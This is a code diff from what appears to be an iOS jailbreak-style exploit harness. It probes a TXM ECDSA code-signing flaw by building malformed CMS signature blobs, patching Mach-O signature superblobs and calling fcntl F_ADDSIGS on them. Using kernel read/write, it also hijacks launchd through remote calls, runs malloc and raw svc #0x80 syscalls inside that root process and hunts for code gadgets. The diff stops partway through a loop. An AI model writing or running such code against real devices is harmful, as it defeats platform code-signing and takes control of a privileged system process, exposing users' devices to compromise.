@@ -1351,23 +1351,29 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
     self = [super init];
     if (self) {
         _identifier = @"root.txm.window_l4_oob";
-        _title = @"TXM ECDSA Window L<4 v6";
-        _subtitle = @"24A446 TXM bit-reader L=1 via cs_blob CMS (slot 0x10000, sel 24) and profile CMS on fresh-inode Mach-O copies via fcntl + launchd spawn.";
+        _title = @"TXM ECDSA Window L<4 v6.2";
+        _subtitle = @"24A446 TXM window L=1 via cs_blob CMS (slot 0x10000) and profile CMS on fresh-inode Mach-O copies; verified launchd fnAdjust gate.";
         _icon = @"exclamationmark.shield.fill";
         _section = KPTestSectionRoot;
         _excludedFromRunAll = YES;
         _lastRunPassed = NO;
-        _statusSummary = @"Not run (v6 fresh-inode + fcntl)";
+        _statusSummary = @"Not run (v6.2 fresh-inode matrix)";
     }
     return self;
 }
 
+static void KPXT6FlushBuf(NSMutableString *buf) {
+    if (buf && buf.length) {
+        KPXT4WriteTraceSync(buf);
+        [buf setString:@""];
+    }
+}
+
 - (NSString *)runReport {
     self.lastRunPassed = NO;
-    self.statusSummary = @"Running v6";
-    NSMutableString *report = [NSMutableString stringWithString:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v6 (%s) ===\n"];
-    // Put ASCII marker via %s into report format? Keep explicit ASCII C string in binary:
-    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v6 marker=%s ===\n", "txm6-v2"]];
+    self.statusSummary = @"Running v6.2";
+    NSMutableString *report = [NSMutableString string];
+    [report setString:[NSString stringWithFormat:@"=== KexProofV6 TXM Bit-Reader L<4 Probe v6.2 marker=%s ===\n", "txm6-v3"]];
 
     NSString *docsDir = KPXT4DocumentsDir();
     NSString *stagePath = [docsDir stringByAppendingPathComponent:@"txm_bug_stage.txt"];
@@ -1389,35 +1395,35 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
         bootChanged = (prevBt.tv_sec != btNow.tv_sec) || (prevBt.tv_usec != btNow.tv_usec);
     }
     KPXT4WriteSmallSync(bootPath, [NSData dataWithBytes:&btNow length:sizeof(btNow)]);
-    KPXT4FsyncDir(docsDir);
 
     KPXT4Out(report, @"Device build=%@ machine=%@ pid=%d bootChanged=%d prevStage=%@",
              KPXT4SysctlStr("kern.osversion"), KPXT4SysctlStr("hw.machine"), getpid(), bootChanged,
              prevStageStr.length ? prevStageStr : @"(none)");
-    if (prevStageStr.length) {
-        KPXT4Out(report, @"PREV_STAGE: %@", prevStageStr);
-    }
+    if (prevStageStr.length) KPXT4Out(report, @"PREV_STAGE: %@", prevStageStr);
+
     NSString *prevTrace = [NSString stringWithContentsOfFile:tracePath encoding:NSUTF8StringEncoding error:nil];
     if (prevTrace.length) {
         NSArray<NSString *> *lines = [prevTrace componentsSeparatedByString:@"\n"];
-        NSUInteger start = lines.count > 80 ? lines.count - 80 : 0;
+        NSUInteger start = lines.count > 90 ? lines.count - 90 : 0;
         NSMutableArray<NSString *> *tail = [NSMutableArray array];
         for (NSUInteger i = start; i < lines.count; i++) {
             if (lines[i].length) [tail addObject:lines[i]];
         }
-        KPXT4Out(report, @"=== PREVIOUS TRACE TAIL ===\n%@", [tail componentsJoinedByString:@"\n"]);
+        NSString *dump = [NSString stringWithFormat:@"=== PREVIOUS TRACE TAIL (%lu lines) ===\n%@", (unsigned long)tail.count, [tail componentsJoinedByString:@"\n"]];
+        [report appendFormat:@"%@\n", dump];
+        KPXT4WriteTraceSync([NSString stringWithFormat:@"=== ARCHIVED PREV RUN TRACE ===\n%@", prevTrace]);
         NSString *prevSave = [docsDir stringByAppendingPathComponent:@"txm_bug_trace_prev.log"];
         [[NSFileManager defaultManager] removeItemAtPath:prevSave error:nil];
         [[NSFileManager defaultManager] moveItemAtPath:tracePath toPath:prevSave error:nil];
     }
     KPXT4FsyncDir(docsDir);
+    KPXT4WriteTraceSync(report);
 
     NSString *bundlePath = NSBundle.mainBundle.bundlePath;
     NSString *provPath = [bundlePath stringByAppendingPathComponent:@"embedded.mobileprovision"];
     NSData *origCMS = [NSData dataWithContentsOfFile:provPath];
     NSString *srcExecPath = NSBundle.mainBundle.executablePath;
-    NSString *srcInfoPath = [bundlePath stringByAppendingPathComponent:@"Info.plist"];
-    NSData *infoData = [NSData dataWithContentsOfFile:srcInfoPath];
+    NSData *infoData = [NSData dataWithContentsOfFile:[bundlePath stringByAppendingPathComponent:@"Info.plist"]];
     NSData *srcMacho = [NSData dataWithContentsOfFile:srcExecPath];
     NSString *execName = srcExecPath.lastPathComponent ?: @"KexProofV6";
 
@@ -1428,7 +1434,7 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
              (unsigned long)srcMacho.length, (unsigned long)origCMS.length, profOK,
              (unsigned long)profG.count, (unsigned long)profEContent.length, (unsigned long)infoData.length);
     if (!profOK || !srcMacho.length || !infoData.length) {
-        KPXT4Out(report, @"VERDICT: V6_SRC_INVALID");
+        KPXT4Out(report, @"VERDICT: V62_SRC_INVALID");
         self.statusSummary = @"src invalid";
         return report;
     }
@@ -1449,28 +1455,22 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
             const uint8_t *bp = (const uint8_t *)bl.bytes;
             uint32_t m = bl.length >= 4 ? KPXT6BE32(bp) : 0;
             [sbSummary appendFormat:@"t=0x%x:m=0x%x:l=%lu ", t, m, (unsigned long)bl.length];
-            if (t == 0x10000 && bl.length > 8 && m == 0xfade0b01) {
-                origCSBlobCMS = [bl subdataWithRange:NSMakeRange(8, bl.length - 8)];
-            }
+            if (t == 0x10000 && bl.length > 8 && m == 0xfade0b01) origCSBlobCMS = [bl subdataWithRange:NSMakeRange(8, bl.length - 8)];
             if (t == 0) origCDBlob = bl;
         }
     }
     KPXT4Out(report, @"cs_blob: locOK=%d dataOff=%u dataSize=%u sbParseOK=%d origCSCMSLen=%lu CDLen=%lu slots=[%@]",
-             locOK, csDataOff, csDataSize, sbOK, (unsigned long)origCSBlobCMS.length,
-             (unsigned long)origCDBlob.length, sbSummary);
+             locOK, csDataOff, csDataSize, sbOK, (unsigned long)origCSBlobCMS.length, (unsigned long)origCDBlob.length, sbSummary);
 
     BOOL hasCS = (sbOK && origCSBlobCMS.length > 0 && origCDBlob.length > 0 && csDataSize > 0);
-    if (!hasCS) {
-        uint32_t m0 = srcMacho.length >= 4 ? KPXT6LE32((const uint8_t *)srcMacho.bytes) : 0;
-        KPXT4Out(report, @"cs_blob CMS missing/unparsed (locOK=%d magic=0x%x sbOK=%d csCMSLen=%lu CDLen=%lu) — continuing profile-only variants", locOK, m0, sbOK, (unsigned long)origCSBlobCMS.length, (unsigned long)origCDBlob.length);
-    }
+    NSMutableArray<NSData *> *origCSG = nil;
+    if (origCSBlobCMS.length) KPXTExtractGenuineCertsAndUUID(origCSBlobCMS, &origCSG, nil, nil);
 
     NSData *cSafe = KPXTBlob(kXT_CERT_S_SAFE, sizeof(kXT_CERT_S_SAFE));
     NSData *cTrig = KPXTBlob(kXT_CERT_S_TRIG, sizeof(kXT_CERT_S_TRIG));
 
-    // Build cs_blob CMS variants: compact (signer cert only -> fits original datasize) and full (with orig certs for fcntl)
-    NSArray<NSString *> *csLabels = @[@"cs-sa", @"cs-cd"];
     NSMutableArray<NSDictionary *> *csVariants = [NSMutableArray array];
+    NSArray<NSString *> *csLabels = @[@"cs-sa", @"cs-cd"];
     for (NSUInteger vi = 0; hasCS && vi < csLabels.count; vi++) {
         int zMode = (vi == 0) ? 0 : 1;
         NSString *baseLabel = csLabels[vi];
@@ -1481,21 +1481,19 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
             NSData *full = KPXT6BuildECSignerCMS(origCSBlobCMS, sc, nil, YES, zMode, origCDBlob, isTrig);
             NSString *lbl = [NSString stringWithFormat:@"%@-%@", baseLabel, isTrig ? @"TRIG" : @"SAFE"];
             if (!compact || !full) {
-                KPXT4Out(report, @"[%@] CMS build FAILED (compact=%d full=%d)", lbl, compact != nil, full != nil);
+                KPXT4Out(report, @"[%@] CMS build FAILED compact=%d full=%d", lbl, compact != nil, full != nil);
                 continue;
             }
+            NSUInteger expFull = 1 + (origCSG ? origCSG.count : 0);
             NSString *errC = KPXT6SelfCheckECMS(compact, sc, 1, nil);
-            NSMutableArray<NSData *> *origCSG = nil; KPXTExtractGenuineCertsAndUUID(origCSBlobCMS, &origCSG, nil, nil); NSUInteger expFull = 1 + (origCSG ? origCSG.count : 0);
             NSString *errF = KPXT6SelfCheckECMS(full, sc, expFull, nil);
             if (errC || errF) {
                 KPXT4Out(report, @"[%@] self-check failed compact=%@ full=%@", lbl, errC ?: @"ok", errF ?: @"ok");
                 continue;
             }
-            NSData *wrapper = KPXT6MakeBlobWrapper(compact);
-            NSData *rebuiltSB = KPXT6RebuildSuperblobReplacingSlot(origSB, 0x10000, wrapper);
-            NSData *fullWrapper = KPXT6MakeBlobWrapper(full);
-            NSData *rebuiltSBFull = KPXT6RebuildSuperblobReplacingSlot(origSB, 0x10000, fullWrapper);
-            BOOL sbFits = (rebuiltSB.length <= csDataSize);
+            NSData *rebuiltSB = KPXT6RebuildSuperblobReplacingSlot(origSB, 0x10000, KPXT6MakeBlobWrapper(compact));
+            NSData *rebuiltSBFull = KPXT6RebuildSuperblobReplacingSlot(origSB, 0x10000, KPXT6MakeBlobWrapper(full));
+            BOOL sbFits = (rebuiltSB.length > 0 && rebuiltSB.length <= csDataSize);
             KPXT4Out(report, @"[%@] built CMS compact=%lu full=%lu sbCompact=%lu sbFull=%lu dataSize=%u fits=%d",
                      lbl, (unsigned long)compact.length, (unsigned long)full.length,
                      (unsigned long)rebuiltSB.length, (unsigned long)rebuiltSBFull.length, csDataSize, sbFits);
@@ -1507,7 +1505,6 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
         }
     }
 
-    // Profile CMS variants
     NSMutableArray<NSDictionary *> *profVariants = [NSMutableArray array];
     NSArray<NSDictionary *> *profSpecs = @[
         @{@"tag": @"prof-sa", @"z": @0, @"mid": @NO},
@@ -1542,102 +1539,38 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
         }
     }
 
-    // =========================================================================
-    // FAMILY A: direct app fcntl(F_ADDSIGS=59 / F_ADDFILESIGS=61) on fresh files
-    // Runs BEFORE any KRW/RemoteCall so results survive any later TXM panic.
-    // =========================================================================
-    KPXT4SetDurableStage(@"v6_familyA_start");
-    NSUInteger faIdx = 0, faDone = 0;
-    NSMutableArray<NSDictionary *> *faQueue = [NSMutableArray array];
-    [faQueue addObject:@{@"label": @"base-orig", @"trigger": @NO, @"sb": origSB, @"cmsKind": @"BASE"}];
-    for (NSDictionary *cv in csVariants) {
-        [faQueue addObject:@{
-            @"label": cv[@"label"], @"trigger": cv[@"trigger"],
-            @"sb": cv[@"sbFull"], @"sbCompact": cv[@"sb"], @"cmsKind": @"CS",
-        }];
-    }
-
-    for (NSDictionary *item in (origSB.length ? faQueue : @[])) {
-        @autoreleasepool {
-            NSString *label = item[@"label"];
-            NSData *sbFull = item[@"sb"];
-            NSData *sbCompact = item[@"sbCompact"] ?: sbFull;
-            BOOL isBase = [item[@"cmsKind"] isEqualToString:@"BASE"];
-
-            for (int which = 0; which < 2; which++) {
-                int cmd = (which == 0) ? 59 : 61;
-                @autoreleasepool {
-                    faIdx++;
-                    NSData *sbUse = (which == 0) ? sbFull : sbCompact;
-                    if (which == 1 && !isBase && sbCompact.length > csDataSize) {
-                        KPXT4Out(report, @"[fa-f61 %@] skip: sbCompact=%lu > dataSize=%u", label, (unsigned long)sbCompact.length, csDataSize);
-                        continue;
-                    }
-                    BOOL okP = NO;
-                    NSData *fileData = srcMacho;
-                    if (which == 1) {
-                        if (isBase) {
-                            fileData = srcMacho;
-                            okP = YES;
-                        } else {
-                            fileData = KPXT6PatchMachoCSRegion(srcMacho, sbCompact, csDataOff, csDataSize, &okP);
-                        }
-                        if (!okP || !fileData) {
-                            KPXT4Out(report, @"[fa-f61 %@] Mach-O patch failed sbLen=%lu dataSize=%u — skipping f61", label, (unsigned long)sbCompact.length, csDataSize);
-                            continue;
-                        }
-                    }
-
-                    KPXT4SetDurableStage([NSString stringWithFormat:@"v6_fa_call cmd=%d idx=%lu label=%@ kind=%@", cmd, (unsigned long)faIdx, label, item[@"kind"]]);
-                    NSString *fp = [docsDir stringByAppendingPathComponent:[NSString stringWithFormat:@"txm6_a_%lu.bin", (unsigned long)faIdx]];
-                    [[NSFileManager defaultManager] removeItemAtPath:fp error:nil];
-                    NSError *werr = nil;
-                    BOOL wrote = [fileData writeToFile:fp options:NSDataWritingAtomic error:&werr];
-                    if (!wrote) {
-                        KPXT4Out(report, @"[fa-%@] file write failed: %@", label, werr);
-                        continue;
-                    }
-                    int fd = open(fp.fileSystemRepresentation, O_RDWR | O_CLOEXEC);
-                    int openErr = errno;
-                    int ret = -999, err = 0;
-                    if (fd >= 0) {
-                        errno = 0;
-                        if (cmd == 59) {
-                            struct { uint64_t f0; uint64_t ptr; uint64_t size; } fa59 = {
-                                0, (uint64_t)(uintptr_t)sbUse.bytes, (uint64_t)sbUse.length
-                            };
-                            ret = fcntl(fd, cmd, &fa59);
-                        } else {
-                            struct { uint64_t f0; uint64_t off; uint64_t size; } fa61 = {
-                                0, (uint64_t)csDataOff, (uint64_t)sbUse.length
-                            };
-                            ret = fcntl(fd, cmd, &fa61);
-                        }
-                        err = errno;
-                        close(fd);
-                    } else {
-                        err = openErr;
-                    }
-                    [[NSFileManager defaultManager] removeItemAtPath:fp error:nil];
-                    faDone++;
-                    KPXT4Out(report, @"[FA f%d] label=%@ sbLen=%lu fileOk=%d fd=%d ret=%d errno=%d(%s)",
-                             cmd, label, (unsigned long)sbUse.length, wrote, fd, ret, err, strerror(err));
-                    KPXT4SetDurableStage([NSString stringWithFormat:@"v6_fa_done cmd=%d label=%@ ret=%d errno=%d", cmd, label, ret, err]);
-                }
-            }
+    // Family A: 2 instant diagnostic fcntl probes on existing executable fd (no file copies/writes)
+    KPXT4SetDurableStage(@"v62_familyA_start");
+    int afd = open(srcExecPath.fileSystemRepresentation, O_RDONLY | O_CLOEXEC);
+    int aOpenErr = errno;
+    if (afd >= 0) {
+        if (origSB.length) {
+            struct { uint64_t f0; uint64_t ptr; uint64_t size; } fa59 = {0, (uint64_t)(uintptr_t)origSB.bytes, (uint64_t)origSB.length};
+            errno = 0;
+            int r59 = fcntl(afd, 59, &fa59);
+            int e59 = errno;
+            KPXT4Out(report, @"[FA probe f59 origSB] ret=%d errno=%d(%s)", r59, e59, strerror(e59));
         }
+        if (origSB.length) {
+            struct { uint64_t f0; uint64_t off; uint64_t size; } fa61 = {0, (uint64_t)csDataOff, (uint64_t)origSB.length};
+            errno = 0;
+            int r61 = fcntl(afd, 61, &fa61);
+            int e61 = errno;
+            KPXT4Out(report, @"[FA probe f61 origSB] ret=%d errno=%d(%s)", r61, e61, strerror(e61));
+        }
+        close(afd);
+    } else {
+        KPXT4Out(report, @"[FA probe] open srcExecPath failed errno=%d", aOpenErr);
     }
-    KPXT4Out(report, @"Family A done: %lu fcntl calls completed without reboot", (unsigned long)faDone);
+    KPXT4SetDurableStage(@"v62_familyA_done");
 
-    // =========================================================================
-    // KRW bulk session + launchd RemoteCall session (proven v5 pattern)
-    // =========================================================================
+    // KRW bulk + launchd session
     int quiesceSt = krw_transport_quiesce(10000);
     BOOL bulkActive = KPS3BeginBulkSession(report);
-    KPXT4Out(report, @"KRW bulk session begin: quiesce=%d bulkActive=%d (marker=%s)", quiesceSt, bulkActive, "txm6-v2");
+    KPXT4Out(report, @"KRW bulk session begin: quiesce=%d bulkActive=%d (marker=%s)", quiesceSt, bulkActive, "txm6-v3");
     @try {
         if (!bulkActive) {
-            KPXT4Out(report, @"VERDICT: V6_BULK_KRW_BEGIN_FAIL");
+            KPXT4Out(report, @"VERDICT: V62_BULK_KRW_BEGIN_FAIL");
             self.statusSummary = @"Bulk KRW begin fail";
             return report;
         }
@@ -1664,41 +1597,27 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
             BOOL lOk = (lProcRO && KPRReadKObjPtr(lProcRO + KP24A446ProcROTaskOffset) == launchdTask);
             procPreflightOK = (launchdProc && lPid == 1 && lOk && selfTask && prTask == selfTask);
             if (!procPreflightOK) usleep(300000);
-            else (void)prTask;
         }
         KPXT4Out(report, @"proc preflight ok=%d lPid=%u selfTask=0x%llx launchdTask=0x%llx", procPreflightOK, lPid,
                  (unsigned long long)selfTask, (unsigned long long)launchdTask);
         if (!procPreflightOK) {
-            KPXT4Out(report, @"VERDICT: V6_PREFLIGHT_PROC_LAYOUT_FAIL");
+            KPXT4Out(report, @"VERDICT: V62_PREFLIGHT_PROC_LAYOUT_FAIL");
             self.statusSummary = @"proc preflight fail";
             return report;
         }
 
         uint64_t localScrSlide = KPRLocalSharedCacheSlide();
-        uint32_t taskSharedOff = 0;
-        if (localScrSlide && localScrSlide < 0x100000000ULL) {
-            uint32_t fastScr = 0;
-            if (KPRRead32(selfTask + 0x644, &fastScr) && fastScr == (uint32_t)localScrSlide) {
-                taskSharedOff = 0x644;
-            } else {
-                uint8_t blob[0x200];
-                if (KPRReadBuf(selfTask + 0x500, blob, sizeof(blob))) {
-                    for (size_t o = 0; o + 4 <= sizeof(blob); o += 4) {
-                        uint32_t v = 0;
-                        memcpy(&v, blob + o, 4);
-                        if (v == (uint32_t)localScrSlide) { taskSharedOff = (uint32_t)(0x500 + o); break; }
-                    }
-                }
-            }
-        }
-        int64_t fnAdjust = 0;
-        if (taskSharedOff && localScrSlide) {
-            uint32_t tScr = 0;
-            if (KPRRead32(launchdTask + taskSharedOff, &tScr) && tScr != 0 &&
-                tScr != (uint32_t)localScrSlide && tScr < 0x10000000U) {
-                fnAdjust = (int64_t)tScr - (int64_t)(uint32_t)localScrSlide;
-            }
-        }
+        uint32_t selfScr = 0, lScr = 0;
+        BOOL haveSelfScr = KPRRead32(selfTask + 0x644, &selfScr);
+        BOOL haveLScr = KPRRead32(launchdTask + 0x644, &lScr);
+        BOOL fnOk = (haveSelfScr && haveLScr &&
+                     (selfScr & 0xfffU) == 0 && (lScr & 0xfffU) == 0 &&
+                     selfScr != 0xffffffffU && lScr != 0xffffffffU &&
+                     selfScr == (uint32_t)localScrSlide);
+        int64_t fnAdjust = fnOk ? ((int64_t)lScr - (int64_t)selfScr) : 0;
+        if (fnOk && ((uint64_t)fnAdjust & 0xfffULL) != 0) fnOk = NO;
+        KPXT4Out(report, @"fnAdjust strict check: localScrSlide=0x%llx selfScr(0x644)=0x%x lScr(0x644)=0x%x fnAdjust=%lld fnOk=%d",
+                 (unsigned long long)localScrSlide, selfScr, lScr, (long long)fnAdjust, fnOk);
 
         KPRSession ls;
         memset(&ls, 0, sizeof(ls));
@@ -1709,23 +1628,69 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
 
         @try {
             NSString *ldVerdict = nil, *ldSummary = nil;
-            if (!KPRLaunchdSessionStart(&ls, launchdTask, slide, selfTask, srep, "txm6-ld", &ldVerdict, &ldSummary)) {
+            if (!KPRLaunchdSessionStart(&ls, launchdTask, slide, selfTask, srep, "txm62-ld", &ldVerdict, &ldSummary)) {
                 lsStarted = ls.active;
-                KPXT4Out(report, @"launchd session start failed: %@ %@ — aborting launchd part (Family A already logged)", ldVerdict, ldSummary);
-                KPXT4Out(report, @"VERDICT: V6_LAUNCHD_SESSION_FAIL_AFTER_FA (Family A fcntl results above are complete)");
-                self.statusSummary = [NSString stringWithFormat:@"FA done (%lu calls), launchd session fail", (unsigned long)faDone];
+                KPXT6FlushBuf(srep);
+                KPXT4Out(report, @"launchd session start failed: %@ %@ — clean stop (no launchd fn called)", ldVerdict, ldSummary);
+                KPXT4Out(report, @"VERDICT: V62_LAUNCHD_SESSION_FAIL_SAFE");
+                self.statusSummary = @"launchd session fail (clean)";
                 return report;
             }
             lsStarted = YES;
+            KPXT6FlushBuf(srep);
             KPXT4Out(report, @"launchd session started thread=0x%llx", (unsigned long long)ls.thread);
+
+            if (!fnOk) {
+                KPXT4Out(report, @"fnAdjust unverified -> REFUSING any launchd RemoteCall fn jump (launchd left untouched); restoring session");
+                KPXT4Out(report, @"VERDICT: V62_FNADJUST_UNVERIFIED_SAFE_STOP");
+                self.statusSummary = @"fnAdjust unverified (no jump)";
+                return report;
+            }
+
+            // Verify getpid/getuid/geteuid before malloc
+            uint64_t getpidFn = KPRTargetFn(KPRFnAddr("getpid"), fnAdjust);
+            uint64_t getuidFn = KPRTargetFn(KPRFnAddr("getuid"), fnAdjust);
+            uint64_t geteuidFn = KPRTargetFn(KPRFnAddr("geteuid"), fnAdjust);
+            KPXT4Out(report, @"launchd fn VAs: getpid=0x%llx getuid=0x%llx geteuid=0x%llx malloc=0x%llx",
+                     (unsigned long long)getpidFn, (unsigned long long)getuidFn,
+                     (unsigned long long)geteuidFn, (unsigned long long)KPRTargetFn(KPRFnAddr("malloc"), fnAdjust));
+
+            uint64_t rPidRaw = 0, rUidRaw = 0, rEuidRaw = 0;
+            KPXT4SetDurableStage(@"v62_rc_getpid");
+            BOOL pidCall = KPRSessionCall(&ls, getpidFn, NULL, 0, NULL, 0, 6000, &rPidRaw, srep, "v62.getpid");
+            KPXT6FlushBuf(srep);
+            int32_t rPid = KPRRetInt32(rPidRaw);
+            KPXT4Out(report, @"ld.getpid: call=%d r=%d havePending=%d", pidCall, rPid, ls.havePending);
+
+            BOOL rootIdsOK = NO;
+            if (pidCall && rPid == 1 && ls.havePending) {
+                KPXT4SetDurableStage(@"v62_rc_getuid");
+                BOOL uidCall = KPRSessionCall(&ls, getuidFn, NULL, 0, NULL, 0, 6000, &rUidRaw, srep, "v62.getuid");
+                KPXT6FlushBuf(srep);
+                KPXT4SetDurableStage(@"v62_rc_geteuid");
+                BOOL euidCall = uidCall && KPRSessionCall(&ls, geteuidFn, NULL, 0, NULL, 0, 6000, &rEuidRaw, srep, "v62.geteuid");
+                KPXT6FlushBuf(srep);
+                rootIdsOK = (uidCall && euidCall && KPRRetInt32(rUidRaw) == 0 && KPRRetInt32(rEuidRaw) == 0 && ls.havePending);
+                KPXT4Out(report, @"ld.getuid/geteuid: uid=%d euid=%d rootIdsOK=%d pending=%d", KPRRetInt32(rUidRaw), KPRRetInt32(rEuidRaw), rootIdsOK, ls.havePending);
+            }
+            KPXT4SetDurableStage([NSString stringWithFormat:@"v62_rootids_checked ok=%d", rootIdsOK]);
+
+            if (!rootIdsOK) {
+                KPXT4Out(report, @"VERDICT: V62_FNADJUST_GATE_FAILED_NO_MALLOC (launchd pid check did not pass; stopping cleanly)");
+                self.statusSummary = @"fnAdjust getpid gate failed (clean)";
+                return report;
+            }
 
             uint64_t mallocFn = KPRTargetFn(KPRFnAddr("malloc"), fnAdjust);
             uint64_t ma[1] = { 0x100000 };
             uint64_t lbufRaw = 0;
-            if (!KPRSessionCall(&ls, mallocFn, ma, 1, NULL, 0, 6000, &lbufRaw, srep, "txm6.malloc") ||
-                !KPRIsPlausibleUserPtr(lbufRaw)) {
-                KPXT4Out(report, @"launchd malloc(1MB) failed");
-                KPXT4Out(report, @"VERDICT: V6_LAUNCHD_MALLOC_FAIL_AFTER_FA");
+            KPXT4SetDurableStage(@"v62_rc_malloc");
+            BOOL mallocOK = KPRSessionCall(&ls, mallocFn, ma, 1, NULL, 0, 6000, &lbufRaw, srep, "txm62.malloc");
+            KPXT6FlushBuf(srep);
+            KPXT4Out(report, @"launchd malloc(1MB): ok=%d raw=0x%llx pending=%d", mallocOK, (unsigned long long)lbufRaw, ls.havePending);
+            if (!mallocOK || !KPRIsPlausibleUserPtr(lbufRaw)) {
+                KPXT4Out(report, @"VERDICT: V62_LAUNCHD_MALLOC_FAIL_CLEAN");
+                self.statusSummary = @"launchd malloc fail (clean)";
                 return report;
             }
             lbuf = lbufRaw;
@@ -1736,7 +1701,6 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
                 return report;
             }
 
-            // Find svc #0x80 followed by plain ret (0xd65f03c0) in local libsystem syscall stub
             uint64_t svcLocal = 0;
             NSArray<NSString *> *candsFn = @[@"getpid", @"getuid", @"close", @"read", @"write", @"unlink", @"mkdir", @"chmod"];
             for (NSString *fnName in candsFn) {
@@ -1753,12 +1717,13 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
                 if (svcLocal) break;
             }
             uint64_t svcLD = svcLocal ? KPRTargetFn(svcLocal, fnAdjust) : 0;
-            KPXT4Out(report, @"svc#0x80;ret gadget: local=0x%llx launchd=0x%llx fnAdjust=%lld",
-                     (unsigned long long)svcLocal, (unsigned long long)svcLD, (long long)fnAdjust);
+            KPXT4Out(report, @"svc#0x80;ret gadget: local=0x%llx launchd=0x%llx aligned=%d",
+                     (unsigned long long)svcLocal, (unsigned long long)svcLD, (svcLD & 3) == 0);
 
             uint64_t pathAddr = lbuf + 0x8000;
             uint64_t childArgAddr = lbuf + 0x9000;
-            KPRPlantString(&ls, setjmpFn, childArgAddr, "--child-probe", srep, "txm6.childarg");
+            KPRPlantString(&ls, setjmpFn, childArgAddr, "--child-probe", srep, "txm62.childarg");
+            KPXT6FlushBuf(srep);
 
             KPXTLd ldCtx;
             memset(&ldCtx, 0, sizeof(ldCtx));
@@ -1775,86 +1740,113 @@ static NSString *KPXT6SelfCheckECMS(NSData *cms, NSData *wantSignerCert, NSUInte
             ldCtx.killFn = KPXT_LdFn(&ldCtx, "kill");
             ldCtx.accessFn = KPXT_LdFn(&ldCtx, "access");
 
-            NSString *workRoot = [bundlePath stringByAppendingPathComponent:@"txm6_runs"];
+            NSString *workRoot = [bundlePath stringByAppendingPathComponent:@"txm7_runs"];
             NSMutableString *ioRep = [[NSMutableString alloc] init];
             BOOL mkRoot = KPXT_LdMkdirChmod(&ldCtx, workRoot, 0755, ioRep);
             KPXT4Out(report, @"workRoot mkdir/chmod %@ -> %d", workRoot, mkRoot);
+            KPXT6FlushBuf(ioRep);
 
-            // Family B: fcntl(F_ADDSIGS=59) inside launchd via raw svc #0x80 (SYS_fcntl_nocancel=406)
-            if (svcLD) {
-                KPXT4SetDurableStage(@"v6_familyB_start");
+            // Family B: fcntl(F_ADDSIGS=59) in launchd via svc #0x80, fast sb load via single read() into lbuf memory
+            if (svcLD && (svcLD & 3) == 0) {
+                KPXT4SetDurableStage(@"v62_familyB_start");
                 NSMutableArray<NSDictionary *> *fbItems = [NSMutableArray array];
-                [fbItems addObject:@{@"label": @"base-orig", @"kind": @"BASE", @"trigger": @NO, @"sbFull": origSB}];
+                if (origSB.length) [fbItems addObject:@{@"label": @"base-orig", @"kind": @"BASE", @"sbFull": origSB}];
                 for (NSDictionary *cv in csVariants) [fbItems addObject:cv];
+                NSString *sbStageLocal = [docsDir stringByAppendingPathComponent:@"txm62_ld_sb.bin"];
                 NSUInteger bi = 0, fbDone = 0;
                 for (NSDictionary *it in fbItems) {
                     @autoreleasepool {
+                        if (!ls.havePending) break;
                         bi++;
                         NSString *lbl = it[@"label"];
                         NSData *sbUse = it[@"sbFull"] ?: it[@"sb"];
-                                                NSString *laPath = [workRoot stringByAppendingPathComponent:[NSString stringWithFormat:@"la_%lu.bin", (unsigned long)bi]];
-                        KPXT4_LdUnlink(&ldCtx, laPath, ioRep);
-                        KPXT4SetDurableStage([NSString stringWithFormat:@"v6_fb_prep idx=%lu label=%@", (unsigned long)bi, lbl]);
-                        BOOL copied = KPXT_LdCopyDataFile(&ldCtx, srcExecPath, laPath, srcMacho.length, ioRep);
-                        if (!copied || sbUse.length == 0 || sbUse.length > 0x4b000) {
-                            KPXT4Out(report, @"[FB %@] prep failed copied=%d sbLen=%lu", lbl, copied, (unsigned long)sbUse.length);
-                            KPXT4_LdUnlink(&ldCtx, laPath, ioRep);
+                        if (!sbUse.length || sbUse.length > 0x28000) {
+                            KPXT4Out(report, @"[FB %@] skip sbLen=%lu", lbl, (unsigned long)sbUse.length);
                             continue;
                         }
+                        [sbUse writeToFile:sbStageLocal atomically:YES];
+                        NSString *laPath = [workRoot stringByAppendingPathComponent:[NSString stringWithFormat:@"la_%lu.bin", (unsigned long)bi]];
+                        KPXT4_LdUnlink(&ldCtx, laPath, ioRep);
+                        KPXT4SetDurableStage([NSString stringWithFormat:@"v62_fb_prep idx=%lu label=%@", (unsigned long)bi, lbl]);
+                        BOOL copied = KPXT_LdCopyDataFile(&ldCtx, srcExecPath, laPath, srcMacho.length, ioRep);
+                        KPXT6FlushBuf(ioRep);
 
+                        // Read sb from local staging file into launchd memory dataSlot via open/read/close RemoteCall
                         uint64_t pp = ldCtx.bufBase + 0x10000;
                         uint64_t dataSlot = ldCtx.bufBase + 0x12000;
                         uint64_t structAddr = lbuf + 0x60000;
-                        KPXT4SetDurableStage([NSString stringWithFormat:@"v6_fb_fcntl label=%@ kind=%@ sbLen=%lu", lbl, it[@"kind"], (unsigned long)sbUse.length]);
+                        BOOL loadOK = NO;
+                        if (KPRPlantString(&ls, setjmpFn, pp, sbStageLocal.UTF8String, srep, "v62.sbstg.p")) {
+                            uint64_t soa[3] = { pp, O_RDONLY, 0 };
+                            uint64_t sor = 0;
+                            if (KPRSessionCall(&ls, ldCtx.openFn, soa, 3, NULL, 0, 6000, &sor, srep, "v62.sbstg.open")) {
+                                int32_t sfd = KPRRetInt32(sor);
+                                if (sfd >= 0) {
+                                    uint64_t totalR = 0;
+                                    while (totalR < sbUse.length) {
